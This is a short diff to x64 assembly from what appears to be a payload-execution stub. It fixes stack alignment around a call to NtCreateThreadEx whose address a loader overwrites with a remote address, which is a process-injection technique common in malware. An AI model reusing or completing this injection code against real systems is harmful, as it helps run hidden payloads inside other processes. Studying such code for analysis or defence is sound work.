@@ -48,14 +48,13 @@ Execute_payload:
 	push 0
 	push 0
 	push 0
-	push 0
 	mov rax, 2222222222222222h
 	push rax
 
-	sub rsp, 28h
+	sub rsp, 20h
 	mov rax, 3333333333333333h  ; loader will over write 3333... with remote addr
 	call rax  ; NtcreatethreadEx
-	add rsp, 68h
+	add rsp, 58h
 
 	pop r11
 	pop r10
